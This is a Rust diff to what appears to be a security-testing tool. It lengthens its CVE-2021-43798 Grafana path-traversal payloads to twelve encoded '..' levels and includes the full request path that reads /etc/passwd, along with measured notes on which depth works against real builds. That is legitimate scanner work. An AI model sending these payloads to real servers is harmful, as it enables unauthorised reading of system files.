@@ -396,9 +396,31 @@ fn fill_path_template(
 /// reports under. Fixed array, never a map, because the plan has to be reproducible: the same spec
 /// and depth must compose the same cases in the same order (the payload-pack loader and `plan_order`
 /// both rely on that).
+/// Path-carried traversal vectors: twelve `..` levels, then the file.
+///
+/// The depth is measured, not stylistic. Against the real affected product booted from the
+/// upstream image (Grafana 8.0.4, commit `81fef5b4b4`, `/api/health`-verified), three levels --
+/// the shape this repo shipped until now -- gets `404`: the climb never leaves the plugin
+/// directory, so a shallow vector sends a request whose answer means nothing about the class.
+/// Same request, only more levels: 3..7 -> `404`, 8..30 -> `200` carrying `root:x:0:0:`. Eight
+/// levels is the observed minimum for that product; twelve is shipped to cover a deeper install
+/// root, and over-climbing is provably harmless -- a filesystem root absorbs the extra `..`, so
+/// the vulnerable server still answers `200` at 30 levels and the patched build (8.0.7, commit
+/// `822ff7595e`) answers `404` at every depth tried, 3 through 30: the extra depth cannot
+/// manufacture a false positive. The full per-shape differential is archived with the fixture
+/// (see `tests/fixtures/cve-2021-43798/EXPECTED.md`, "Real-product differential").
+///
+/// Both shapes keep the same `expected_behavior`, so the negative case stays provable rather
+/// than silent: the judge passes only on a real rejection (see `push_path_carried_cases`).
 const PATH_TRAVERSAL_VECTORS: [(&str, &str); 2] = [
-    ("single", "..%2f..%2f..%2fetc%2fpasswd"),
-    ("double", "..%252f..%252f..%252fetc%252fpasswd"),
+    (
+        "single",
+        "..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd",
+    ),
+    (
+        "double",
+        "..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252fetc%252fpasswd",
+    ),
 ];
 
 /// Emit the traversal probes whose `../` travels *in the request line*.
@@ -1538,9 +1560,10 @@ mod tests {
                 .map(|c| c.component.as_str())
                 .collect::<Vec<_>>(),
             vec![
-                // the advisory's own encoding, in the request target, with the plugin slot resolved
-                "/public/plugins/alertlist/..%2f..%2f..%2fetc%2fpasswd",
-                "/public/plugins/alertlist/..%252f..%252f..%252fetc%252fpasswd",
+                // the advisory's own encoding, in the request target, with the plugin slot
+                // resolved, and climbed deep enough to leave the plugin dir on the real product
+                "/public/plugins/alertlist/..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd",
+                "/public/plugins/alertlist/..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252fetc%252fpasswd",
             ],
             "{:?}",
             cases.iter().map(|c| &c.component).collect::<Vec<_>>()
